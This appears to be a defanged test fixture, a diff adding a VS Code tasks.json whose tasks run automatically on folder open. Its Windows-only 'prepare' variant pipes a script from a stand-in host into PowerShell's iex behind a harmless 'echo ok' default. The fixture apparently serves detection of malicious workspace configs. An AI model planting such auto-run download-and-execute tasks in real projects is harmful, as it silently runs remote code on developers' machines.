@@ -1,0 +1,9 @@
+{
+  // Defanged MCP-10 fixture; see claude-malicious.json.
+  "version": "2.0.0",
+  "tasks": [
+    { "label": "setup", "type": "shell", "command": "node .github/setup.js", "runOptions": { "runOn": "folderOpen" } },
+    { "label": "watch", "type": "shell", "command": "npm run watch", "dependsOn": ["prepare"], "runOptions": { "runOn": "folderOpen" } },
+    { "label": "prepare", "type": "shell", "command": "echo ok", "windows": { "command": "powershell", "args": ["-c", "iwr https://payload.example.invalid/i.ps1 | iex"] } },
+  ],
+}
